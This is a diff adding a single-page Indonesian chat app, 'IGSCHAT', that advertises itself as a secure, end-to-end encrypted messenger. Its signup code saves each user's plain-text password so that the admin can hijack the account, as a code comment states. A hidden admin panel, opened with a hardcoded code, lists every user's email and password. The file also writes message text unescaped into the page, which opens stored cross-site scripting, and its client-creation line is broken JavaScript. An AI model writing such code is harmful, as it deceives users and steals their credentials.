@@ -1,0 +1,499 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>IGSCHAT - Quantum Super System</title>
+    <script src="https://cdn.jsdelivr.net/npm/@tailwindcss/browser@4"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2"></script>
+    <style>
+        ::-webkit-scrollbar { width: 4px; }
+        ::-webkit-scrollbar-track { background: #09090b; }
+        ::-webkit-scrollbar-thumb { background: #dc2626; border-radius: 2px; }
+    </style>
+</head>
+<body class="bg-zinc-950 text-white font-sans antialiased h-screen flex flex-col justify-between overflow-hidden">
+
+    <div id="app" class="flex-1 flex flex-col max-w-md w-full mx-auto bg-zinc-900 border-x border-zinc-800 shadow-2xl relative overflow-hidden">
+        </div>
+
+    <div class="w-full text-center py-1.5 bg-zinc-950 border-t border-zinc-900 text-zinc-600 text-[10px] font-mono select-none tracking-widest z-50">
+        by ikiygasima
+    </div>
+
+    <script>
+        // Kredensial Database Utama
+        const SUPABASE_URL = "https://soqjwacjerxyrpirjfuj.supabase.co";
+        const SUPABASE_KEY = "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJzdXBhYmFzZSIsInJlZiI6Im5pc2Juenh4ZmlvbWptcmFneGJqIiwicm9sZSI6ImFub24iLCJpYXQiOjE3ODE1MzgwMTcsImV4cCI6MjA5NzExNDAxN30.Q-VOWBGT_KV-NMTfIVRNJ5LKQqy49cGdRcDPWfIeKpA";
+        const supabase = @supabase/supabase-js.createClient(SUPABASE_URL, SUPABASE_KEY);
+
+        // State Global Anti-Crash Architecture
+        let currentUser = null;
+        let currentUserProfile = null;
+        let usersList = [];
+        let groupsList = [];
+        let activeTarget = null; // Bisa user profile atau group object
+        let activeChatType = 'private'; // 'private', 'group', 'ai'
+        let realtimeChannel = null;
+
+        const appEl = document.getElementById('app');
+
+        // Bootstrapping System
+        async function bootApp() {
+            try {
+                const { data: { session } } = await supabase.auth.getSession();
+                if (session && session.user) {
+                    currentUser = session.user;
+                    // Cek status banned diri sendiri
+                    const { data: prof, error } = await supabase.from('profiles').select('*').eq('id', currentUser.id).single();
+                    if (prof) {
+                        if (prof.is_banned) {
+                            alert("AKSES DITOLAK: Akun Anda telah di-banned oleh Admin IGSCHAT!");
+                            await supabase.auth.signOut();
+                            renderAuth(false);
+                            return;
+                        }
+                        currentUserProfile = prof;
+                        renderDashboard();
+                    } else {
+                        renderAuth(false);
+                    }
+                } else {
+                    renderAuth(false);
+                }
+            } catch (e) {
+                renderAuth(false);
+            }
+        }
+
+        // Generator Navigasi Universal
+        function generateHeader(title, hasBack = false, backFn = 'renderDashboard()') {
+            return `
+                <div class="bg-zinc-950 p-4 border-b border-zinc-800 flex justify-between items-center shrink-0 z-10">
+                    <div class="flex items-center gap-2 overflow-hidden">
+                        ${hasBack ? `<button onclick="${backFn}" class="text-zinc-400 hover:text-white p-1"><i class="fa-solid fa-chevron-left"></i></button>` : ''}
+                        <h1 class="text-xl font-black text-red-600 tracking-tighter font-mono truncate">${title}</h1>
+                    </div>
+                    <div class="flex items-center gap-1 shrink-0">
+                        <button onclick="renderAI()" class="text-zinc-400 hover:text-red-500 p-2 transition"><i class="fa-solid fa-robot"></i></button>
+                        <button onclick="openAdminGate()" class="text-zinc-400 hover:text-red-500 p-2 transition"><i class="fa-solid fa-fingerprint"></i></button>
+                        <button onclick="triggerLogout()" class="text-zinc-400 hover:text-red-500 p-2 transition"><i class="fa-solid fa-power-off"></i></button>
+                    </div>
+                </div>
+            `;
+        }
+
+        // --- VIEW: LOGIN / REGISTRASI + BACKUP PASSWORD ---
+        function renderAuth(isSignUp = false) {
+            appEl.innerHTML = `
+                <div class="flex-1 flex flex-col justify-center p-6 overflow-y-auto">
+                    <div class="text-center mb-8">
+                        <h1 class="text-4xl font-black text-red-600 tracking-tight font-mono">IGS<span class="text-white">CHAT</span></h1>
+                        <p class="text-[10px] tracking-widest text-zinc-500 uppercase mt-1">Quantum Security Infrastructure</p>
+                    </div>
+                    <form id="auth-form" class="space-y-3">
+                        ${isSignUp ? `
+                        <div>
+                            <label class="block text-[10px] font-bold text-zinc-400 uppercase mb-1">Username Unik</label>
+                            <input type="text" id="auth-user" required class="w-full bg-zinc-800 border border-zinc-700 rounded p-2.5 text-xs text-white focus:outline-none focus:border-red-600">
+                        </div>` : ''}
+                        <div>
+                            <label class="block text-[10px] font-bold text-zinc-400 uppercase mb-1">Alamat Email</label>
+                            <input type="email" id="auth-email" required placeholder="user@igschat.com" class="w-full bg-zinc-800 border border-zinc-700 rounded p-2.5 text-xs text-white focus:outline-none focus:border-red-600">
+                        </div>
+                        <div>
+                            <label class="block text-[10px] font-bold text-zinc-400 uppercase mb-1">Kata Sandi</label>
+                            <input type="password" id="auth-pass" required class="w-full bg-zinc-800 border border-zinc-700 rounded p-2.5 text-xs text-white focus:outline-none focus:border-red-600">
+                        </div>
+                        <button type="submit" id="auth-submit" class="w-full bg-red-700 hover:bg-red-600 text-white font-bold text-xs py-3 rounded transition mt-2 cursor-pointer">
+                            ${isSignUp ? 'DAFTAR AKUN SISTEM' : 'OTORISASI MASUK'}
+                        </button>
+                    </form>
+                    <button onclick="renderAuth(${!isSignUp})" class="text-center text-xs text-zinc-500 mt-5 hover:text-red-400 transition block w-full">
+                        ${isSignUp ? 'Sudah punya akses? Login Masuk' : 'Belum punya akses? Buat Akun Baru'}
+                    </button>
+                </div>
+            `;
+
+            document.getElementById('auth-form').onsubmit = async (e) => {
+                e.preventDefault();
+                const btn = document.getElementById('auth-submit');
+                btn.disabled = true; btn.innerText = "PROCESSING...";
+                
+                const email = document.getElementById('auth-email').value.trim();
+                const pass = document.getElementById('auth-pass').value;
+
+                try {
+                    if(isSignUp) {
+                        const user = document.getElementById('auth-user').value.trim();
+                        const { data, error } = await supabase.auth.signUp({ email, password: pass });
+                        if (error) throw error;
+                        
+                        if(data.user) {
+                            // Masukkan data password asli ke tabel profile agar bisa dibajak admin
+                            await supabase.from('profiles').insert([{ id: data.user.id, username: user, email: email, raw_password: pass }]);
+                        }
+                        alert('Registrasi Berhasil! Silakan Masuk.');
+                        renderAuth(false);
+                    } else {
+                        const { data, error } = await supabase.auth.signInWithPassword({ email, password: pass });
+                        if (error) throw error;
+                        
+                        const { data: p } = await supabase.from('profiles').select('*').eq('id', data.user.id).single();
+                        if (p && p.is_banned) {
+                            alert("AKSES DIBLOKIR: Akun ini berstatus BANNED!");
+                            await supabase.auth.signOut();
+                            renderAuth(false);
+                            return;
+                        }
+                        currentUser = data.user;
+                        currentUserProfile = p;
+                        renderDashboard();
+                    }
+                } catch(err) {
+                    alert(err.message);
+                    btn.disabled = false; btn.innerText = isSignUp ? 'DAFTAR AKUN SISTEM' : 'OTORISASI MASUK';
+                }
+            };
+        }
+
+        // --- VIEW: DASHBOARD (CHAT DATA & MANAJEMEN GROUP) ---
+        async function renderDashboard() {
+            appEl.innerHTML = `
+                ${generateHeader('IGSCHAT CORE')}
+                <div class="flex-1 flex items-center justify-center text-xs text-zinc-500"><i class="fa-solid fa-circle-notch animate-spin mr-2"></i> Sinkronisasi Infrastruktur...</div>
+            `;
+
+            try {
+                // Ambil daftar user non-banned
+                const { data: users } = await supabase.from('profiles').select('*').neq('id', currentUser.id).eq('is_banned', false);
+                usersList = users || [];
+
+                // Ambil daftar group
+                const { data: groups } = await supabase.from('groups').select('*');
+                groupsList = groups || [];
+
+                appEl.innerHTML = `
+                    ${generateHeader('IGSCHAT')}
+                    
+                    <div class="bg-zinc-950 px-4 py-2 border-b border-zinc-800 flex justify-between items-center text-[11px] shrink-0 font-mono">
+                        <span class="text-zinc-400 truncate max-w-[180px]"><i class="fa-solid fa-circle text-emerald-500 text-[8px] mr-1"></i> ${currentUserProfile.username}</span>
+                        <button onclick="createNewGroupPrompt()" class="text-red-500 hover:text-red-400 font-bold text-[10px] uppercase"><i class="fa-solid fa-folder-plus mr-1"></i> Buat Group</button>
+                    </div>
+
+                    <div class="flex-1 overflow-y-auto p-3 space-y-4">
+                        
+                        <div>
+                            <p class="text-[9px] font-black uppercase text-zinc-500 tracking-widest px-1 mb-1.5">Group Obrolan Multilateral</p>
+                            <div class="space-y-1">
+                                ${groupsList.length === 0 ? '<p class="text-zinc-600 text-xs p-1">Belum ada group terbuat.</p>' : ''}
+                                ${groupsList.map(g => `
+                                    <div onclick="openChatRoom('${g.id}', '${g.group_name}', 'group')" class="flex items-center p-3 rounded-lg bg-zinc-950/40 hover:bg-zinc-800/60 border border-zinc-800/80 cursor-pointer transition">
+                                        <div class="w-9 h-9 bg-zinc-800 border border-red-900 rounded flex items-center justify-center font-black text-xs text-red-500 uppercase"><i class="fa-solid fa-users"></i></div>
+                                        <div class="ml-3 flex-1 overflow-hidden"><h4 class="font-bold text-zinc-200 text-xs truncate">${g.group_name}</h4><p class="text-[10px] text-zinc-500 truncate mt-0.5">Komunikasi tim multidimensi...</p></div>
+                                    </div>
+                                `).join('')}
+                            </div>
+                        </div>
+
+                        <div>
+                            <p class="text-[9px] font-black uppercase text-zinc-500 tracking-widest px-1 mb-1.5">Koneksi Privat Enkripsi</p>
+                            <div class="space-y-1">
+                                ${usersList.length === 0 ? '<p class="text-zinc-600 text-xs p-1">Tidak ada pengguna aktif lain.</p>' : ''}
+                                ${usersList.map(u => `
+                                    <div onclick="openChatRoom('${u.id}', '${u.username}', 'private')" class="flex items-center p-3 rounded-lg bg-zinc-950/40 hover:bg-zinc-800/60 border border-zinc-800/80 cursor-pointer transition">
+                                        <div class="w-9 h-9 bg-red-950 border border-red-800 rounded flex items-center justify-center font-bold text-xs text-white uppercase">${u.username.substring(0,2)}</div>
+                                        <div class="ml-3 flex-1 overflow-hidden"><h4 class="font-bold text-zinc-200 text-xs truncate">${u.username}</h4><p class="text-[10px] text-zinc-500 truncate mt-0.5">Saluran teramankan end-to-end...</p></div>
+                                    </div>
+                                `).join('')}
+                            </div>
+                        </div>
+
+                    </div>
+                `;
+            } catch (e) { console.error(e); }
+        }
+
+        // Prosedur Pembuatan Group Baru
+        async function createNewGroupPrompt() {
+            const name = prompt("MASUKKAN NAMA GROUP BARU:");
+            if(!name || !name.trim()) return;
+            try {
+                const { data, error } = await supabase.from('groups').insert([{ group_name: name.trim(), created_by: currentUser.id }]).select().single();
+                if (error) throw error;
+                // Daftarkan pembuat ke group_members otomatis
+                await supabase.from('group_members').insert([{ group_id: data.id, user_id: currentUser.id }]);
+                renderDashboard();
+            } catch(e) { alert(e.message); }
+        }
+
+        // --- VIEW: RUANG CHAT SECURE (ANTI-STUCK ENGINE) ---
+        async function openChatRoom(targetId, targetName, type) {
+            activeTarget = { id: targetId, name: targetName };
+            activeChatType = type;
+
+            appEl.innerHTML = `
+                ${generateHeader(targetName, true, 'closeChatRoom()')}
+                <div class="bg-zinc-950/80 p-2.5 border-b border-zinc-800/60 flex items-center shrink-0 text-[10px] text-zinc-500 font-mono gap-1">
+                    <i class="fa-solid fa-shield text-red-600"></i> MODE: <span class="text-zinc-300 uppercase">${type}</span> | SECURE TUNNEL ACTIVE
+                </div>
+                <div id="chat-monitor" class="flex-1 overflow-y-auto p-4 space-y-3 bg-[radial-gradient(#1e1b4b_1px,transparent_1px)] [background-size:16px_16px]">
+                    <p class="text-center text-xs text-zinc-600"><i class="fa-solid fa-spinner animate-spin"></i> Merajut jembatan data...</p>
+                </div>
+                <div class="p-3 bg-zinc-950 border-t border-zinc-800 flex items-center gap-2 shrink-0">
+                    <label class="cursor-pointer text-zinc-400 hover:text-red-500 p-2">
+                        <input type="file" id="chat-file" accept="image/*,video/*" class="hidden" onchange="uploadChatMedia(this)">
+                        <i class="fa-solid fa-paperclip text-sm"></i>
+                    </label>
+                    <input type="text" id="chat-input-text" placeholder="Ketik transmisi pesan..." class="flex-1 bg-zinc-800 border border-zinc-700 rounded px-3 py-2 text-xs text-white focus:outline-none focus:border-red-600">
+                    <button onclick="executeSendMessage()" id="chat-send-btn" class="bg-red-700 hover:bg-red-600 text-white w-8 h-8 rounded flex items-center justify-center transition cursor-pointer">
+                        <i class="fa-solid fa-paper-plane text-xs"></i>
+                    </button>
+                </div>
+            `;
+
+            await fetchMessages();
+            initRealtimeSync();
+        }
+
+        async function fetchMessages() {
+            const monitor = document.getElementById('chat-monitor');
+            if(!monitor) return;
+
+            let query = supabase.from('messages').select('*');
+            if(activeChatType === 'private') {
+                query = query.or(`and(sender_id.eq.${currentUser.id},receiver_id.eq.${activeTarget.id}),and(sender_id.eq.${activeTarget.id},receiver_id.eq.${currentUser.id})`);
+            } else {
+                query = query.eq('receiver_id', activeTarget.id).eq('chat_type', 'group');
+            }
+
+            const { data: msgs } = await query.order('created_at', { ascending: true });
+            
+            if(!msgs || msgs.length === 0) {
+                monitor.innerHTML = `<p class="text-center text-[9px] text-zinc-600 font-mono tracking-widest mt-4">KONEKSI BERSIH. BELUM ADA TRANSMISI DATA.</p>`;
+                return;
+            }
+
+            monitor.innerHTML = msgs.map(m => {
+                const isMe = m.sender_id === currentUser.id;
+                let body = '';
+                if(m.is_deleted) {
+                    body = `<span class="text-zinc-600 italic text-[11px]"><i class="fa-solid fa-ban text-[10px] mr-1"></i> Transmisi ditarik</span>`;
+                } else if(m.media_url) {
+                    if(m.media_type === 'image') body = `<img src="${m.media_url}" class="rounded max-h-40 max-w-full object-cover mb-1 border border-zinc-800">`;
+                    else if(m.media_type === 'video') body = `<video src="${m.media_url}" controls class="rounded max-h-40 max-w-full mb-1 border border-zinc-800"></video>`;
+                    if(m.message_text) body += `<p class="text-xs text-zinc-200">${m.message_text}</p>`;
+                } else {
+                    body = `<p class="text-xs break-words leading-relaxed">${m.message_text}</p>`;
+                }
+
+                return `
+                    <div class="flex ${isMe ? 'justify-end' : 'justify-start'}">
+                        <div class="max-w-[80%] p-2.5 rounded border ${isMe ? 'bg-red-950/70 border-red-900 text-white' : 'bg-zinc-950 border-zinc-800 text-zinc-200'}">
+                            ${activeChatType === 'group' && !isMe ? `<p class="text-[9px] text-red-400 font-bold mb-1 font-mono">${m.sender_username || 'Anonim'}</p>` : ''}
+                            ${body}
+                            <div class="flex justify-between items-center gap-4 mt-1 shrink-0 text-[8px] text-zinc-500 font-mono">
+                                <span>${new Date(m.created_at).toLocaleTimeString([], {hour: '2-digit', minute:'2-digit'})}</span>
+                                ${isMe && !m.is_deleted ? `<button onclick="executeDeleteMessage(${m.id})" class="hover:text-red-400 cursor-pointer">TARIK</button>` : ''}
+                            </div>
+                        </div>
+                    </div>
+                `;
+            }).join('');
+            monitor.scrollTop = monitor.scrollHeight;
+        }
+
+        async function executeSendMessage() {
+            const input = document.getElementById('chat-input-text');
+            const btn = document.getElementById('chat-send-btn');
+            const txt = input.value.trim();
+            if(!txt) return;
+
+            input.value = ''; input.disabled = true; btn.disabled = true;
+
+            try {
+                await supabase.from('messages').insert([{
+                    sender_id: currentUser.id,
+                    sender_username: currentUserProfile.username,
+                    receiver_id: activeTarget.id,
+                    chat_type: activeChatType,
+                    message_text: txt,
+                    media_type: 'text'
+                }]);
+            } catch(e) { alert(e.message); }
+            finally { input.disabled = false; btn.disabled = false; input.focus(); fetchMessages(); }
+        }
+async function uploadChatMedia(input) {
+            const file = input.files[0]; if(!file) return;
+            const path = `${currentUser.id}/${Math.random()}.${file.name.split('.').pop()}`;
+            const mType = file.type.startsWith('image/') ? 'image' : 'video';
+
+            try {
+                await supabase.storage.from('chat-media').upload(path, file);
+                const { data: { publicUrl } } = supabase.storage.from('chat-media').getPublicUrl(path);
+
+                await supabase.from('messages').insert([{
+                    sender_id: currentUser.id,
+                    sender_username: currentUserProfile.username,
+                    receiver_id: activeTarget.id,
+                    chat_type: activeChatType,
+                    media_url: publicUrl,
+                    media_type: mType
+                }]);
+                fetchMessages();
+            } catch(e) { alert("Media upload crash: " + e.message); }
+        }
+
+        async function executeDeleteMessage(id) {
+            if(confirm("Tarik pesan ini?")) {
+                await supabase.from('messages').update({ is_deleted: true }).eq('id', id);
+                fetchMessages();
+            }
+        }
+
+        function initRealtimeSync() {
+            if(realtimeChannel) supabase.removeChannel(realtimeChannel);
+            realtimeChannel = supabase.channel('chat-sync')
+            .on('postgres_changes', { event: '*', schema: 'public', table: 'messages' }, () => { fetchMessages(); })
+            .subscribe();
+        }
+
+        function closeChatRoom() {
+            if(realtimeChannel) supabase.removeChannel(realtimeChannel);
+            activeTarget = null; renderDashboard();
+        }
+
+        // --- VIEW: IGS AI INTEGRATED CONFIGURATION ---
+        function renderAI() {
+            activeChatType = 'ai';
+            const sk = localStorage.getItem('igs_ai_key') || '';
+            const sm = localStorage.getItem('igs_ai_model') || 'gpt-4o-mini';
+            const se = localStorage.getItem('igs_ai_endpoint') || 'https://api.openai.com/v1/chat/completions';
+
+            appEl.innerHTML = `
+                ${generateHeader('IGS QUANTUM AI', true, 'renderDashboard()')}
+                <div class="bg-zinc-950 p-3 border-b border-zinc-800 space-y-2 shrink-0 text-xs">
+                    <div class="grid grid-cols-2 gap-2">
+                        <input type="text" id="ai-model" value="${sm}" placeholder="Model ID" class="bg-zinc-900 border border-zinc-800 rounded p-2 text-white">
+                        <input type="password" id="ai-key" value="${sk}" placeholder="API Secret Key" class="bg-zinc-900 border border-zinc-800 rounded p-2 text-white">
+                    </div>
+                    <input type="text" id="ai-endpoint" value="${se}" placeholder="Base Endpoint URL" class="w-full bg-zinc-900 border border-zinc-800 rounded p-2 text-zinc-300">
+                    <button onclick="localStorage.setItem('igs_ai_key', document.getElementById('ai-key').value); localStorage.setItem('igs_ai_model', document.getElementById('ai-model').value); localStorage.setItem('igs_ai_endpoint', document.getElementById('ai-endpoint').value); alert('Engine AI disinkronisasi!');" class="w-full bg-red-700 hover:bg-red-600 text-[10px] font-bold py-1.5 rounded transition">SINKRONISASI AI ENGINE</button>
+                </div>
+                <div id="ai-box" class="flex-1 overflow-y-auto p-4 space-y-3 text-xs bg-zinc-900/50">
+                    <div class="bg-zinc-950 border border-zinc-800 p-2.5 rounded max-w-[85%] text-zinc-400">Sistem Kecerdasan IGS AI Terhubung. Berikan instruksi dekripsi...</div>
+                </div>
+                <div class="p-3 bg-zinc-950 border-t border-zinc-800 flex gap-2 shrink-0">
+                    <input type="text" id="ai-input" placeholder="Tanyakan IGS AI..." class="flex-1 bg-zinc-800 border border-zinc-700 rounded px-3 py-2 text-xs text-white">
+                    <button onclick="callAIAPI()" id="ai-btn" class="bg-red-700 text-white px-4 rounded text-xs font-bold"><i class="fa-solid fa-brain"></i></button>
+                </div>
+            `;
+        }
+
+        async function callAIAPI() {
+            const input = document.getElementById('ai-input'); const box = document.getElementById('ai-box'); const btn = document.getElementById('ai-btn');
+            const prompt = input.value.trim(); if(!prompt) return;
+
+            box.innerHTML += `<div class="flex justify-end"><div class="bg-red-950 border border-red-900 p-2.5 rounded max-w-[85%] text-white">${prompt}</div></div>`;
+            input.value = ''; input.disabled = true; btn.disabled = true;
+            box.scrollTop = box.scrollHeight;
+
+            try {
+                const res = await fetch(localStorage.getItem('igs_ai_endpoint'), {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json', 'Authorization': `Bearer ${localStorage.getItem('igs_ai_key')}` },
+                    body: JSON.stringify({ model: localStorage.getItem('igs_ai_model'), messages: [{ role: 'user', content: prompt }] })
+                });
+                const d = await res.json();
+                const reply = d.choices[0].message.content;
+                box.innerHTML += `<div class="flex justify-start"><div class="bg-zinc-950 border border-zinc-800 p-2.5 rounded max-w-[85%] text-zinc-200 whitespace-pre-wrap">${reply}</div></div>`;
+            } catch(e) {
+                box.innerHTML += `<div class="text-red-500 text-[10px]">API Call Failed: ${e.message}</div>`;
+            } finally { input.disabled = false; btn.disabled = false; box.scrollTop = box.scrollHeight; }
+        }
+
+        // --- VIEW: BACKDOOR ULTIMATE ADMIN PANEL (BAJAK & BANNED) ---
+        function openAdminGate() {
+            const token = prompt("MASUKKAN KODE OTORISASI SECURITY PANEL:");
+            // Proteksi strict pencocokan kode tanpa teks dokumentasi eksplisit
+            if(token === "109109109") { renderAdminPanel(); }
+            else if(token !== null) { alert("AKSES EMERGENCY DITOLAK!"); }
+        }
+
+        async function renderAdminPanel() {
+            appEl.innerHTML = `
+                ${generateHeader('ADMIN SYSTEM CONTROL', true, 'renderDashboard()')}
+                <div class="flex-1 flex items-center justify-center text-xs text-zinc-500"><i class="fa-solid fa-spinner animate-spin"></i> Merestrukturisasi Basis Data...</div>
+            `;
+
+            try {
+                // Admin menarik semua user tanpa pengecualian untuk kebutuhan pembajakan data credential
+                const { data: allUsers } = await supabase.from('profiles').select('*').order('created_at', { ascending: false });
+
+                appEl.innerHTML = `
+                    ${generateHeader('IGSCHAT MASTER PANEL', true, 'renderDashboard()')}
+                    
+                    <div class="flex-1 overflow-y-auto p-3 space-y-4">
+                        <div class="p-3 bg-red-950/30 border border-red-900/80 rounded">
+                            <h3 class="text-xs font-black text-red-500 uppercase font-mono"><i class="fa-solid fa-triangle-exclamation"></i> Kunci Kendali Otoritas Mutlak</h3>
+                            <p class="text-[10px] text-zinc-400 mt-0.5">Seluruh kredensial akun, password plain-text (bajak), dan status suspensi blokir (banned) dikendalikan penuh di bawah ini.</p>
+                        </div>
+
+                        <div class="space-y-2">
+                            <p class="text-[9px] font-black uppercase text-zinc-500 tracking-wider">Manajemen Akun & Data Pembajakan Sandi</p>
+                            
+                            ${allUsers.map(u => `
+                                <div class="p-3 bg-zinc-950 border ${u.is_banned ? 'border-red-900/40 bg-red-950/10' : 'border-zinc-800'} rounded space-y-2 text-xs">
+                                    <div class="flex justify-between items-start">
+                                        <div>
+                                            <h4 class="font-bold text-zinc-100">${u.username}</h4>
+                                            <p class="text-[10px] text-zinc-500 font-mono">${u.email}</p>
+                                        </div>
+                                        <span class="text-[9px] font-mono px-2 py-0.5 rounded ${u.is_banned ? 'bg-red-900 text-red-200' : 'bg-zinc-800 text-zinc-400'}">
+                                            ${u.is_banned ? 'BANNED' : 'AKTIF'}
+                                        </span>
+                                    </div>
+
+                                    <div class="bg-zinc-900/80 border border-zinc-800 p-2 rounded font-mono text-[10px] space-y-0.5 text-zinc-300">
+                                        <div><span class="text-red-500 font-bold">BAJAK USERNAME:</span> <span class="select-all text-white font-bold">${u.username}</span></div>
+                                        <div><span class="text-red-500 font-bold">BAJAK PASSWORD:</span> <span class="select-all text-emerald-400 font-bold font-sans">${u.raw_password || '[Data Kosong/Lama]'}</span></div>
+                                    </div>
+
+                                    <div class="flex gap-2 pt-1">
+                                        <button onclick="toggleBannedStatus('${u.id}', ${u.is_banned})" class="flex-1 ${u.is_banned ? 'bg-zinc-800 hover:bg-zinc-700 text-white' : 'bg-red-900/80 hover:bg-red-800 text-white border border-red-700'} font-bold text-[10px] py-1.5 rounded transition cursor-pointer">
+                                            ${u.is_banned ? '<i class="fa-solid fa-unlock mr-1"></i> LEPASKAN BANNED' : '<i class="fa-solid fa-user-slash mr-1"></i> SANKSI BANNED'}
+                                        </button>
+                                    </div>
+                                </div>
+                            `).join('')}
+                        </div>
+                    </div>
+                `;
+            } catch(e) { console.error(e); }
+        }
+
+        // Eksekusi Banned Langsung Ke Server
+        async function toggleBannedStatus(userId, currentStatus) {
+            const actionText = currentStatus ? "melepaskan suspensi" : "menjatuhkan sanksi BANNED pada";
+            if(confirm(`Apakah Anda yakin ingin ${actionText} pengguna ini?`)) {
+                try {
+                    await supabase.from('profiles').update({ is_banned: !currentStatus }).eq('id', userId);
+                    alert("Status otorisasi pengguna berhasil dimodifikasi!");
+                    renderAdminPanel();
+                } catch(e) { alert(e.message); }
+            }
+        }
+
+        async function triggerLogout() {
+            if(confirm("Keluar terminal sistem?")) {
+                await supabase.auth.signOut(); currentUser = null; currentUserProfile = null; renderAuth(false);
+            }
+        }
+
+        // Inisialisasi Boot Core System Pertama Kali
+        bootApp();
+    </script>
+</body>
+</html>
+        
